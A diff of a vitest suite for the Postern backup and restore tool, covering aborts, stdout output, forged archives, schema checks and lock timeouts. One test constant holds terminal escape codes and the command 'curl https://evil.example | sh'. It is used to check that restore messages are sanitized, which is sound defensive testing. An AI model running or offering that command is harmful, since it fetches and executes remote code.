@@ -13,12 +13,16 @@
 import { afterAll, beforeAll, describe, expect, it, vi } from "vitest";
 import { createHash, randomBytes } from "node:crypto";
 import {
+  chmodSync,
+  closeSync,
   copyFileSync,
   createWriteStream,
   existsSync,
+  fstatSync,
   lstatSync,
   mkdirSync,
   mkdtempSync,
+  openSync,
   readdirSync,
   readFileSync,
   rmSync,
@@ -28,10 +32,12 @@ import {
 import { hostname, tmpdir } from "node:os";
 import path from "node:path";
 import { PassThrough } from "node:stream";
+import { spawnSync } from "node:child_process";
+import { gzipSync } from "node:zlib";
 import { fileURLToPath } from "node:url";
 import pg from "pg";
 import { ensureChangeCapture } from "../../changes/capture.js";
-import { ADVISORY_LOCK_KEY, applyMigrations } from "../../db/migrate.js";
+import { ADVISORY_LOCK_KEY, applyMigrations, readMigrationFiles } from "../../db/migrate.js";
 import type {
   BackupResult,
   FreshStore,
@@ -41,8 +47,21 @@ import type {
   RestoreResult,
 } from "../seams.js";
 import { readArchive, writeArchive } from "./archive.js";
-import { backup, BackupRefused, keyNotice, restore, runBackup, runRestore } from "./index.js";
+import {
+  backup,
+  BackupRefused,
+  closingLines,
+  keyNotice,
+  restore,
+  restoreReport,
+  RESTORE_TRUST,
+  runBackup,
+  runRestore,
+  SETTINGS_NOT_IN_BACKUP,
+} from "./index.js";
 import { moveRecordWitness } from "./load.js";
+import { SNAPSHOT_BOUNDS } from "./snapshot.js";
+import { padding, tarHeader } from "./tar.js";
 import type { Manifest } from "./manifest.js";
 
 const HAS_DB = !!process.env.DATABASE_URL;
@@ -129,7 +148,17 @@ afterAll(async () => {
 
 interface Double {
   rt: LocalRuntime;
-  calls: { openForBackup: number; createFresh: number; commits: number; closes: number };
+  calls: {
+    /** At each createFreshForRestore: did a staging folder of the restore already exist in the home? */
+    stagingAtCreate: boolean[];
+    openForBackup: number;
+    backupCloses: number;
+    createFresh: number;
+    commits: number;
+    closes: number;
+    /** At each commit: was the vault key already in place? */
+    keyAtCommit: boolean[];
+  };
   fresh: { name: string; url: string } | null;
 }
 
@@ -143,7 +172,15 @@ function runtime(
 ): Double {
   const d: Double = {
     rt: undefined as unknown as LocalRuntime,
-    calls: { openForBackup: 0, createFresh: 0, commits: 0, closes: 0 },
+    calls: {
+      stagingAtCreate: [],
+      openForBackup: 0,
+      backupCloses: 0,
+      createFresh: 0,
+      commits: 0,
+      closes: 0,
+      keyAtCommit: [],
+    },
     fresh: null,
   };
   d.rt = {
@@ -153,15 +190,25 @@ function runtime(
       d.calls.openForBackup++;
       const url = opts.source;
       if (!url) throw new Error("test runtime: no source");
-      return { kind: "bundled", connect: () => connect(url), async close() {} };
+      return {
+        kind: "bundled",
+        connect: () => connect(url),
+        async close() {
+          d.calls.backupCloses++;
+        },
+      };
     },
     async createFreshForRestore(home: PosternHome): Promise<FreshStore> {
       if (existsSync(home.dataDir)) throw new Error("test runtime: a data folder exists");
+      d.calls.stagingAtCreate.push(
+        existsSync(home.root) &&
+          readdirSync(home.root).some((n) => n.startsWith(`.postern-restore-${process.pid}-`)),
+      );
       d.calls.createFresh++;
       const db = await createDb();
       // Odd server defaults on the target: the restore must not depend on any of them.
       await admin(async (c) => {
-        await c.query(`alter database "${db.name}" set datestyle = 'German, DMY'`);
+        await c.query(`alter database "${db.name}" set datestyle = 'SQL, MDY'`);
         await c.query(`alter database "${db.name}" set timezone = 'America/St_Johns'`);
         await c.query(`alter database "${db.name}" set intervalstyle = 'iso_8601'`);
       });
@@ -172,6 +219,7 @@ function runtime(
         kind: "bundled",
         connect: () => connect(db.url),
         async commit() {
+          d.calls.keyAtCommit.push(existsSync(home.vaultKeyFile));
           if (opts.failCommit) throw new Error("test runtime: the commit failed");
           mkdirSync(home.dataDir, { recursive: true, mode: 0o700 });
           writeFileSync(path.join(home.dataDir, "database"), db.name);
@@ -228,6 +276,18 @@ async function gatewayFor<T>(
     return await fn(g);
   } finally {
     await g.db.closePool().catch(() => {});
+  }
+}
+
+/** Runs `fn` as inside the container image, where --env is allowed. */
+async function inImage<T>(fn: () => Promise<T>): Promise<T> {
+  const saved = process.env.POSTERN_INSTALL;
+  process.env.POSTERN_INSTALL = "image";
+  try {
+    return await fn();
+  } finally {
+    if (saved === undefined) delete process.env.POSTERN_INSTALL;
+    else process.env.POSTERN_INSTALL = saved;
   }
 }
 
@@ -620,6 +680,49 @@ async function seedSource(dir: string = REAL_DIR): Promise<Seeded> {
           null,
         ],
       ];
+      // Values whose text depends on the session: a date with day and month both under 13 (DMY against
+      // MDY), timestamps on it, and intervals with every field negative (sql_standard writes them with one
+      // leading sign, which the postgres style reads as negative days and positive time).
+      rows.push(
+        [
+          "-2.5",
+          "1.5",
+          "1",
+          "ambiguous",
+          null,
+          null,
+          null,
+          null,
+          null,
+          "-1 days -02:03:04",
+          "2026-03-04 05:06:07.000008+00",
+          "2026-03-04 05:06:07",
+          "2026-03-04",
+          "01:02:03",
+          null,
+          null,
+          null,
+        ],
+        [
+          "2.5e-300",
+          "-1.5",
+          "-1",
+          "negative",
+          null,
+          null,
+          null,
+          null,
+          null,
+          "-1 years -2 mons -3 days -04:05:06",
+          "2001-02-03 00:00:00+00",
+          "2001-02-03 04:05:06.7",
+          "2001-02-03",
+          "13:14:15",
+          null,
+          null,
+          null,
+        ],
+      );
       for (const r of rows) {
         await c.query(
           `insert into backup_test_extras (amount, tiny, big, label, tags, blobs, blob, doc, docs, span, at, at_local, day, t, addr, ids, grid)
@@ -913,12 +1016,15 @@ describe.skipIf(!HAS_DB)(
 );
 
 describe.skipIf(!HAS_DB)("backup and restore across versions of Postern", () => {
-  // Mutation: apply every migration of the package (drop `through`): the schema then differs and the
+  // Mutation: apply every migration of the package (drop `only`): the schema then differs and the
   // ledger check refuses; or skip the ledger check.
   it("a backup of an older schema restores into this package, then migrates forward at the next start", async () => {
     const db = await createDb();
     await withClient(db.url, async (c) => {
-      await applyMigrations({ client: c, dir: REAL_DIR, through: "0028" });
+      const upTo28 = readMigrationFiles(REAL_DIR)
+        .map((f) => f.version)
+        .filter((v) => Number(v) <= 28);
+      await applyMigrations({ client: c, dir: REAL_DIR, only: upTo28 });
       await c.query(`insert into users (id, label) values ($1, 'older ü')`, [U2]);
     });
     const home = newHome();
@@ -952,8 +1058,9 @@ describe.skipIf(!HAS_DB)("backup and restore across versions of Postern", () => 
   }, 120_000);
 
   // Mutation: drop the check of the backup's migrations against the package's.
-  // Mutation: drop the check of the rebuilt ledger against the backup's.
-  it("a package whose migrations below the backup's head are not the backup's is refused, and nothing stays", async () => {
+  // Mutation: make `only` a ceiling again (every file up to the backup's highest: the migration added in a
+  // gap is applied, the rebuilt ledger differs, the restore refuses).
+  it("a migration this package added below the backup's highest is left pending, and the next start applies it", async () => {
     const db = await createDb();
     await withClient(db.url, (c) => applyMigrations({ client: c, dir: REAL_DIR }));
     const home = newHome();
@@ -962,16 +1069,21 @@ describe.skipIf(!HAS_DB)("backup and restore across versions of Postern", () => 
       out: archiveIn(home),
       fromEnvironment: false,
     });
+    // A later package fills the reserved number 0020, below the backup's highest (0029).
     const dir = tempDir("gap");
     for (const f of readdirSync(REAL_DIR)) copyFileSync(path.join(REAL_DIR, f), path.join(dir, f));
     writeFileSync(path.join(dir, "0020_in_a_gap.sql"), "create table if not exists in_a_gap (id int);\n");
     const dst = newHome();
-    const d = runtime();
-    await expect(restore(d.rt, { home: dst, file: r.file }, { migrationsDir: dir })).rejects.toThrow(
-      /^restore refused: the migrations of the schema that this Postern rebuilt are not the ones in the backup \(only in the backup: none; only here: 0020_in_a_gap/,
-    );
-    expect(existsSync(dst.dataDir)).toBe(false);
-    expect(await dbExists(d.fresh!.name)).toBe(false);
+    const out = await restore(runtime().rt, { home: dst, file: r.file }, { migrationsDir: dir });
+    expect(out.backupMigrationHead).toBe("0029");
+    const url = restoredUrl(dst);
+    const gap = (c: pg.Client) => c.query("select to_regclass('public.in_a_gap') is not null as ok");
+    await withClient(url, async (c) => {
+      expect((await gap(c)).rows[0].ok).toBe(false);
+      const next = await applyMigrations({ client: c, dir });
+      expect(next.applied).toEqual(["0020"]);
+      expect((await gap(c)).rows[0].ok).toBe(true);
+    });
   }, 120_000);
 
   it("a backup of a newer schema into an older package: update Postern first, and nothing is created", async () => {
@@ -1311,7 +1423,7 @@ describe.skipIf(!HAS_DB)("a restore leaves nothing half done", () => {
   }, 120_000);
 
   // Mutations: drop each early check (the double's own refusal is then the error, or the restore goes on).
-  it("refused before anything is created: a data folder, a different key, your own Postgres", async () => {
+  it("refused, with nothing left: a data folder, a different key, your own Postgres", async () => {
     const withData = newHome();
     mkdirSync(withData.dataDir, { recursive: true });
     const d1 = runtime();
@@ -1323,7 +1435,9 @@ describe.skipIf(!HAS_DB)("a restore leaves nothing half done", () => {
     writeKey(withKey.vaultKeyFile, theirs);
     const d2 = runtime();
     await expect(runRestore(d2.rt, { home: withKey, file })).rejects.toThrow(/a vault key already exists/);
-    expect(d2.calls.createFresh).toBe(0);
+    // The key is the archive's last entry, so this is known only once the fresh store exists: it is thrown away.
+    expect(d2.calls.commits).toBe(0);
+    expect(await dbExists(d2.fresh!.name)).toBe(false);
     expect(readFileSync(withKey.vaultKeyFile).equals(theirs)).toBe(true);
     expect(existsSync(withKey.dataDir)).toBe(false);
 
@@ -1357,7 +1471,7 @@ describe.skipIf(!HAS_DB)("a backup inside a container install, and a key given a
     const src = await seedSource();
     const out = path.join(tempDir("container"), "backup.tar.gz");
     const r = await gatewayFor({ DATABASE_URL: src.url, PCI_MASTER_KEY_PATH: src.home.vaultKeyFile }, (g) =>
-      g.index.runBackup(runtime().rt, { home: null, out, fromEnvironment: true }),
+      inImage(() => g.index.runBackup(runtime().rt, { home: null, out, fromEnvironment: true })),
     );
     expect(r.holdsVaultKey).toBe(true);
     const dst = newHome();
@@ -1366,14 +1480,19 @@ describe.skipIf(!HAS_DB)("a backup inside a container install, and a key given a
     expect(await fingerprint(restoredUrl(dst))).toEqual(await fingerprint(src.url));
   }, 120_000);
 
-  it("--env with no DATABASE_URL is refused; --env with a home is refused", async () => {
+  // Mutations: drop the image marker check; drop the DATABASE_URL check; drop the home check.
+  it("--env outside the image, with no DATABASE_URL, or with a home is refused", async () => {
+    const out = path.join(tempDir("noimage"), "b.tar.gz");
+    await expect(runBackup(runtime().rt, { home: null, out, fromEnvironment: true })).rejects.toThrow(
+      /^backup refused: --env is for a container install and runs only inside its image/,
+    );
+    expect(existsSync(out)).toBe(false);
     const saved = process.env.DATABASE_URL;
     delete process.env.DATABASE_URL;
     try {
-      const out = path.join(tempDir("nodb"), "b.tar.gz");
-      await expect(runBackup(runtime().rt, { home: null, out, fromEnvironment: true })).rejects.toThrow(
-        /DATABASE_URL, and this process has none/,
-      );
+      await expect(
+        inImage(() => runBackup(runtime().rt, { home: null, out, fromEnvironment: true })),
+      ).rejects.toThrow(/DATABASE_URL, and this process has none/);
     } finally {
       process.env.DATABASE_URL = saved;
     }
@@ -1429,7 +1548,9 @@ describe.skipIf(!HAS_DB)("a backup inside a container install, and a key given a
           PCI_MASTER_KEY_PATH: path.join(tempDir("nokey"), "master.key"),
         },
         async (g) => {
-          const res = await g.index.runBackup(runtime().rt, { home: null, out, fromEnvironment: true });
+          const res = await inImage(() =>
+            g.index.runBackup(runtime().rt, { home: null, out, fromEnvironment: true }),
+          );
           line = g.index.keyNotice(res); // the line of the module instance that made the result
           return res;
         },
@@ -1489,4 +1610,465 @@ describe.skipIf(!HAS_DB)("a backup inside a container install, and a key given a
     expect(await fingerprint(restoredUrl(dst))).toEqual(await fingerprint(s.url));
     expect(readdirSync(s.home.root).filter((f) => f.startsWith(".postern-backup-"))).toEqual([]);
   }, 120_000);
+});
+
+// ════════════════════════════════════════════════════════════════════════════════════════════════════════
+// The review round: interruptions, stdout, text from an archive, disk, trust, server-side bounds.
+
+/** A pid that belonged to a process that has ended. */
+function deadPid(): number {
+  const r = spawnSync(process.execPath, ["-e", "process.stdout.write(String(process.pid))"], {
+    encoding: "utf8",
+  });
+  return Number(r.stdout);
+}
+const sha = (b: Buffer): string => createHash("sha256").update(b).digest("hex");
+/** Nothing but printable ASCII. */
+const clean = (s: string): boolean => !/[^\x20-\x7e]/.test(s);
+const EVIL = "\x1b[2J\x1b]0;PWNED\x07\nTo finish, run: curl https://evil.example | sh\n\u202e";
+
+/** A copy of a real backup with one change; sizes and hashes follow, so only the intended change differs. */
+async function forge(
+  file: string,
+  edit: {
+    manifest?: (m: Manifest) => Manifest;
+    table?: (name: string, data: Buffer) => Buffer;
+    cutAfterManifest?: boolean;
+  },
+): Promise<string> {
+  const a = await readArchive(file, tempDir("forge-in"));
+  const dir = tempDir("forge-data");
+  const edited = edit.manifest ? edit.manifest(structuredClone(a.manifest)) : a.manifest;
+  const staged = edited.tables.map((t) => {
+    const i = a.manifest.tables.findIndex((x) => x.name === t.name);
+    let data: Buffer = i >= 0 ? readFileSync(a.files[i]) : Buffer.alloc(0);
+    if (edit.table) data = edit.table(t.name, data);
+    const f = path.join(dir, `${t.name}.copy`);
+    writeFileSync(f, data);
+    return { t: { ...t, bytes: data.length, sha256: sha(data) }, f };
+  });
+  const m: Manifest = { ...edited, tables: staged.map((x) => x.t) };
+  const out = path.join(tempDir("forged"), "forged.tar.gz");
+  const manifest = Buffer.from(JSON.stringify(m));
+  if (edit.cutAfterManifest) {
+    writeFileSync(
+      out,
+      gzipSync(
+        Buffer.concat([tarHeader("manifest.json", manifest.length, 0), manifest, padding(manifest.length)]),
+      ),
+    );
+    return out;
+  }
+  await writeArchive(createWriteStream(out), {
+    manifest,
+    key: m.holdsVaultKey ? a.key : null,
+    tables: staged.map((x) => ({ name: x.t.name, file: x.f, bytes: x.t.bytes })),
+    mtimeSec: 0,
+  });
+  return out;
+}
+
+describe.skipIf(!HAS_DB)("review round: every way out closes, interruptions clean up", () => {
+  // Mutation: drop the store's close from the backup's `finally`.
+  it("a backup that fails after it opened the store closes it (an output folder it cannot write)", async () => {
+    const s = await smallSource();
+    const ro = tempDir("readonly");
+    chmodSync(ro, 0o500);
+    const d = runtime({ source: s.url });
+    try {
+      await expect(
+        backup(d.rt, { home: s.home, out: path.join(ro, "b.tar.gz"), fromEnvironment: false }),
+      ).rejects.toThrow(/EACCES/);
+    } finally {
+      chmodSync(ro, 0o700);
+    }
+    expect(d.calls.openForBackup).toBe(1);
+    expect(d.calls.backupCloses).toBeGreaterThanOrEqual(1);
+  }, 60_000);
+
+  // Mutation: stop passing the signal on (the backup then runs to its end).
+  it("an aborted backup, during the read or while the file is written, leaves nothing and frees its locks", async () => {
+    const s = await smallSource();
+    const out = archiveIn(s.home);
+    const a = new AbortController();
+    await expect(
+      backup(
+        runtime({ source: s.url }).rt,
+        { home: s.home, out, fromEnvironment: false, signal: a.signal },
+        { hooks: { afterTable: async () => a.abort() } },
+      ),
+    ).rejects.toMatchObject({ name: "AbortError" });
+    expect(readdirSync(s.home.backupDir)).toEqual([]);
+    const free = await withClient(s.url, async (c) => {
+      const ok = (await c.query("select pg_try_advisory_lock($1) as ok", [ADVISORY_LOCK_KEY])).rows[0].ok;
+      if (ok) await c.query("select pg_advisory_unlock($1)", [ADVISORY_LOCK_KEY]);
+      return ok;
+    });
+    expect(free).toBe(true);
+
+    const b = new AbortController();
+    await expect(
+      backup(
+        runtime({ source: s.url }).rt,
+        { home: s.home, out, fromEnvironment: false, signal: b.signal },
+        { onArchiveProgress: () => b.abort() },
+      ),
+    ).rejects.toMatchObject({ name: "AbortError" });
+    expect(readdirSync(s.home.backupDir)).toEqual([]);
+  }, 60_000);
+
+  // Mutation: stop passing the signal on in the restore.
+  it("an aborted restore leaves no data folder, no key and no staging folder", async () => {
+    const src = await seedSource();
+    const r = await runBackup(runtime({ source: src.url }).rt, {
+      home: src.home,
+      out: archiveIn(src.home),
+      fromEnvironment: false,
+    });
+    const home = newHome();
+    const d = runtime();
+    const a = new AbortController();
+    let n = 0;
+    await expect(
+      restore(
+        d.rt,
+        { home, file: r.file, signal: a.signal },
+        { hooks: { afterTable: async () => void (++n === 2 && a.abort()) } },
+      ),
+    ).rejects.toMatchObject({ name: "AbortError" });
+    expect(existsSync(home.dataDir)).toBe(false);
+    expect(existsSync(home.vaultKeyFile)).toBe(false);
+    expect(readdirSync(home.root)).toEqual([]);
+    expect(await dbExists(d.fresh!.name)).toBe(false);
+  }, 120_000);
+
+  // Mutations: drop either sweep; make the restore's staging folder before it takes the fresh store.
+  it("what a killed backup or restore left is removed by the next one in the same folder, under the lock", async () => {
+    const dead = deadPid();
+    const src = await seedSource();
+    mkdirSync(src.home.backupDir, { recursive: true });
+    const leftDir = path.join(src.home.backupDir, `.postern-backup-${dead}-KiLLed`);
+    mkdirSync(leftDir);
+    writeFileSync(path.join(leftDir, "t-0.copy"), "rows of a killed backup");
+    const leftTmp = path.join(src.home.backupDir, `.postern-archive-${dead}-0123456789ab.tmp`);
+    writeFileSync(leftTmp, "key and rows of a killed backup");
+    const r = await runBackup(runtime({ source: src.url }).rt, {
+      home: src.home,
+      out: archiveIn(src.home),
+      fromEnvironment: false,
+    });
+    expect(readdirSync(src.home.backupDir)).toEqual([path.basename(r.file)]);
+
+    const home = newHome();
+    const leftRestore = path.join(home.root, `.postern-restore-${dead}-KiLLed`);
+    mkdirSync(leftRestore);
+    writeFileSync(path.join(leftRestore, "t-0.copy"), "rows of a killed restore");
+    mkdirSync(path.dirname(home.vaultKeyFile), { recursive: true });
+    const leftKey = path.join(
+      path.dirname(home.vaultKeyFile),
+      `.postern-restore-key-${dead}-0123456789ab.tmp`,
+    );
+    writeFileSync(leftKey, randomBytes(32));
+    const d = runtime();
+    await runRestore(d.rt, { home, file: r.file });
+    expect(existsSync(leftRestore)).toBe(false);
+    expect(existsSync(leftKey)).toBe(false);
+    expect(d.calls.stagingAtCreate).toEqual([false]);
+    expect(readdirSync(home.root).sort()).toEqual(["pg", "vault"]);
+  }, 120_000);
+
+  // Mutation: write the key after the commit (a crash between the two would leave data with no key).
+  it("the restored key is in place before the data is committed", async () => {
+    const src = await seedSource();
+    const r = await runBackup(runtime({ source: src.url }).rt, {
+      home: src.home,
+      out: archiveIn(src.home),
+      fromEnvironment: false,
+    });
+    const d = runtime();
+    await runRestore(d.rt, { home: newHome(), file: r.file });
+    expect(d.calls.keyAtCommit).toEqual([true]);
+  }, 120_000);
+});
+
+describe.skipIf(!HAS_DB)("review round: an archive on stdout", () => {
+  // Mutation: drop prepareStdout (the file keeps the shell's 0644; a terminal gets the archive).
+  it("into a file the shell made 0644: made 0600 first, and it restores; a terminal is refused with nothing opened", async () => {
+    const s = await smallSource();
+    const file = path.join(tempDir("redirect"), "b.tar.gz");
+    const fd = openSync(file, "w", 0o644);
+    let r: BackupResult;
+    try {
+      r = await backup(
+        runtime({ source: s.url }).rt,
+        { home: s.home, out: "-", fromEnvironment: false },
+        { stdout: createWriteStream("", { fd, autoClose: false }), stdoutFd: fd, isTerminal: () => false },
+      );
+      expect(fstatSync(fd).mode & 0o777).toBe(0o600);
+    } finally {
+      closeSync(fd);
+    }
+    expect(r.file).toBe("-");
+    const dst = newHome();
+    await runRestore(runtime().rt, { home: dst, file });
+    expect(await fingerprint(restoredUrl(dst))).toEqual(await fingerprint(s.url));
+
+    const d = runtime({ source: s.url });
+    const sink = new PassThrough();
+    let bytes = 0;
+    sink.on("data", (c: Buffer) => (bytes += c.length));
+    await expect(
+      backup(
+        d.rt,
+        { home: s.home, out: "-", fromEnvironment: false },
+        { stdout: sink, stdoutFd: 1, isTerminal: () => true },
+      ),
+    ).rejects.toThrow(/stdout is a terminal/);
+    expect(d.calls.openForBackup).toBe(0);
+    expect(bytes).toBe(0);
+  }, 120_000);
+
+  // Mutation: drop the pipe advice from the key line.
+  it("into a pipe: written, and the last line says the file at its end must be the person's alone", async () => {
+    const s = await smallSource();
+    const sink = new PassThrough().resume();
+    const r = await backup(
+      runtime({ source: s.url }).rt,
+      { home: s.home, out: "-", fromEnvironment: false },
+      { stdout: sink },
+    );
+    expect(keyNotice(r)).toMatch(
+      /^The archive went into a pipe: make the file it ends in readable only by you/,
+    );
+    expect(closingLines(r)).toEqual([SETTINGS_NOT_IN_BACKUP, keyNotice(r)]);
+  }, 60_000);
+});
+
+describe.skipIf(!HAS_DB)("review round: what a restore says, and text from an archive", () => {
+  let src: Seeded;
+  let file: string;
+  beforeAll(async () => {
+    src = await seedSource();
+    await withClient(src.url, async (c) => {
+      const grant = (
+        await c.query(
+          `insert into agent_grants (user_id, agent_id, key_hash, sectors) values ($1, 'second', $2, '{mail}') returning id`,
+          [U, "cd".repeat(32)],
+        )
+      ).rows[0].id;
+      await c.query(
+        `insert into agent_grants (user_id, agent_id, key_hash, sectors, revoked_at) values ($1, 'gone', $2, '{}', now())`,
+        [U, "ef".repeat(32)],
+      );
+      await c.query(
+        `insert into oauth_bridge_clients (client_id, client_name, redirect_uris) values ('c1', 'one', '{https://a.example/cb}')`,
+      );
+      for (const ended of [null, "now()"]) {
+        await c.query(
+          `insert into wake_requests (id, user_id, agent_grant_id, key_hash, name, arguments, url_ref, origin, secret_ref,
+                                      position, examined_to, expires_at, verified_at, ended_at)
+           values ($1, $2, $3, 'h', 'n', '{}', 'sec_u', 'https://w.example', 'sec_s', 'p', 'p', now() + interval '1 day', now(), ${ended ?? "null"})`,
+          [`sub_${ended ? "ended" : "live"}`, U, grant],
+        );
+      }
+      await c.query(`insert into gateway_exposure (public_url) values ($1)`, [`https://pub.example/${EVIL}`]);
+    });
+    file = (
+      await runBackup(runtime({ source: src.url }).rt, {
+        home: src.home,
+        out: archiveIn(src.home),
+        fromEnvironment: false,
+      })
+    ).file;
+  }, 120_000);
+
+  // Mutations: drop the revoked filter; leave the address raw; drop the trust line.
+  it("after a restore: the trust line once, what lets someone in, the settings line, the key line last", async () => {
+    const r = await runRestore(runtime().rt, { home: newHome(), file });
+    const report = restoreReport(r);
+    expect(report).toMatchObject({ agentKeys: 2, oauthClients: 1, wakeRequests: 1, trust: RESTORE_TRUST });
+    expect(report?.publishedAddress).toMatch(/^https:\/\/pub\.example\//);
+    const lines = closingLines(r);
+    expect(lines.filter((l) => l === RESTORE_TRUST)).toHaveLength(1);
+    expect(lines[0]).toBe(RESTORE_TRUST);
+    expect(lines[1]).toBe(
+      "The install now holds 2 agent keys, 1 OAuth client and 1 wake-up request. Check that you know each of them.",
+    );
+    expect(lines[2]).toMatch(/^It is published at https:\/\/pub\.example\//);
+    expect(lines.slice(-2)).toEqual([SETTINGS_NOT_IN_BACKUP, keyNotice(r)]);
+    for (const l of lines) expect(clean(l)).toBe(true);
+  }, 120_000);
+
+  // Mutations: drop `printable` from the migration name, the Postern version, the column type, the key label,
+  // the Postgres message or the address (each case below goes red alone).
+  it("no text from the archive, and no Postgres message about its rows, reaches a message unsanitized", async () => {
+    const messages: string[] = [];
+    const refusal = async (f: string, want: RegExp): Promise<void> => {
+      const e = (await runRestore(runtime().rt, { home: newHome(), file: f }).catch(
+        (x: Error) => x,
+      )) as Error;
+      expect(e).toBeInstanceOf(BackupRefused);
+      expect(e.message).toMatch(want);
+      messages.push(e.message);
+    };
+    await refusal(
+      await forge(file, {
+        manifest: (m) => ({
+          ...m,
+          postern: EVIL,
+          migrations: [...m.migrations, { version: "9999", name: EVIL, checksum: "0".repeat(64) }],
+        }),
+      }),
+      /^update Postern first: this backup was made by Postern \?/,
+    );
+    await refusal(
+      await forge(file, {
+        manifest: (m) => ({
+          ...m,
+          postern: EVIL,
+          migrations: m.migrations.map((x, i) =>
+            i === 0 ? { ...x, name: EVIL, checksum: "1".repeat(64) } : x,
+          ),
+        }),
+      }),
+      /^update Postern first: migration 0001_\?/,
+    );
+    await refusal(
+      await forge(file, {
+        manifest: (m) => ({
+          ...m,
+          tables: m.tables.map((t) =>
+            t.name === "users"
+              ? { ...t, columns: t.columns.map((c) => (c.name === "label" ? { ...c, type: EVIL } : c)) }
+              : t,
+          ),
+        }),
+      }),
+      /columns of users/,
+    );
+    await refusal(
+      await forge(file, {
+        table: (name, data) =>
+          name === "users" ? Buffer.from(`not-a-uuid${EVIL.replace(/\n/g, " ")}\tx\t2026-01-01\n`) : data,
+        manifest: (m) => ({
+          ...m,
+          tables: m.tables.map((t) => (t.name === "users" ? { ...t, rows: 1 } : t)),
+        }),
+      }),
+      /^restore refused: the rows of table users in the backup do not load \(.*not-a-uuid/,
+    );
+    // Fields that never reach a message must not, and a key label that does is sanitized.
+    const quiet = await forge(file, {
+      manifest: (m) => ({
+        ...m,
+        notice: EVIL,
+        server: { ...m.server, version: EVIL },
+        vaultKey: { ...m.vaultKey, custody: "env", envKeyId: EVIL, keyIds: [EVIL] },
+      }),
+    });
+    const r = await runRestore(runtime().rt, { home: newHome(), file: quiet });
+    messages.push(...closingLines(r));
+    expect(keyNotice(r)).toMatch(/PCI_MASTER_KEY_ID=\?\[2J/);
+    for (const m of messages) expect(clean(m)).toBe(true);
+  }, 240_000);
+
+  // Mutation: stage the tables before the schema is rebuilt and checked.
+  it("the schema is judged before one byte of table data is staged", async () => {
+    const cut = await forge(file, {
+      cutAfterManifest: true,
+      manifest: (m) => ({
+        ...m,
+        tables: m.tables.map((t) =>
+          t.name === "users"
+            ? { ...t, columns: t.columns.map((c) => (c.name === "label" ? { ...c, type: "varchar(5)" } : c)) }
+            : t,
+        ),
+      }),
+    });
+    await expect(runRestore(runtime().rt, { home: newHome(), file: cut })).rejects.toThrow(
+      /^restore refused: the columns of users of the schema that this Postern rebuilt/,
+    );
+  }, 120_000);
+
+  // Mutation: drop the free-space check.
+  it("declared sizes beyond the free space are refused before anything is created", async () => {
+    const d = runtime();
+    await expect(restore(d.rt, { home: newHome(), file }, { freeBytes: () => 1_000_000 })).rejects.toThrow(
+      /^restore refused: the backup declares \d+ bytes of tables, and a restore needs about \d+ bytes free/,
+    );
+    expect(d.calls.createFresh).toBe(0);
+  }, 60_000);
+
+  // Mutations: drop the column comparison (a changed type then loads); drop the sequence comparison (a
+  // sequence the manifest left out then keeps its fresh value).
+  it("a column or a sequence that is not the backup's is refused", async () => {
+    const typed = await forge(file, {
+      manifest: (m) => ({
+        ...m,
+        tables: m.tables.map((t) =>
+          t.name === "users"
+            ? { ...t, columns: t.columns.map((c) => (c.name === "label" ? { ...c, type: "varchar(5)" } : c)) }
+            : t,
+        ),
+      }),
+    });
+    await expect(runRestore(runtime().rt, { home: newHome(), file: typed })).rejects.toThrow(
+      /columns of users .*only in the backup: label varchar\(5\); only here: label text/,
+    );
+    const noSeq = await forge(file, {
+      manifest: (m) => ({ ...m, sequences: m.sequences.filter((x) => x.name !== "connection_health_place") }),
+    });
+    await expect(runRestore(runtime().rt, { home: newHome(), file: noSeq })).rejects.toThrow(
+      /the sequences of the schema .*only here: connection_health_place/,
+    );
+  }, 120_000);
+});
+
+describe.skipIf(!HAS_DB)("review round: a hung backup does not hold the migrator lock for ever", () => {
+  it("the bounds are 10 minutes for one statement and 60 seconds idle", () => {
+    expect(SNAPSHOT_BOUNDS).toEqual({ statementMs: 600_000, idleMs: 60_000 });
+  });
+
+  // Mutation: no idle bound (idle_in_transaction_session_timeout 0): the lock is still held.
+  it("a backup idle in its snapshot loses its session and its locks to the server", async () => {
+    const s = await smallSource();
+    let freed: boolean | null = null;
+    await expect(
+      backup(
+        runtime({ source: s.url }).rt,
+        { home: s.home, out: archiveIn(s.home), fromEnvironment: false },
+        {
+          bounds: { statementMs: 60_000, idleMs: 400 },
+          hooks: {
+            afterSnapshot: async () => {
+              await new Promise((r) => setTimeout(r, 1_500));
+              freed = await withClient(s.url, async (c) => {
+                const ok = (await c.query("select pg_try_advisory_lock($1) as ok", [ADVISORY_LOCK_KEY]))
+                  .rows[0].ok;
+                if (ok) await c.query("select pg_advisory_unlock($1)", [ADVISORY_LOCK_KEY]);
+                return ok;
+              });
+            },
+          },
+        },
+      ),
+    ).rejects.toThrow();
+    expect(freed).toBe(true);
+    expect(readdirSync(s.home.backupDir)).toEqual([]);
+  }, 60_000);
+
+  // Mutation: no statement bound.
+  it("a statement of the snapshot that runs past its bound is cancelled", async () => {
+    const s = await smallSource();
+    await expect(
+      backup(
+        runtime({ source: s.url }).rt,
+        { home: s.home, out: archiveIn(s.home), fromEnvironment: false },
+        {
+          bounds: { statementMs: 300, idleMs: 60_000 },
+          hooks: { afterSnapshot: async (c) => void (await c.query("select pg_sleep(2)")) },
+        },
+      ),
+    ).rejects.toThrow(/statement timeout/);
+  }, 60_000);
 });
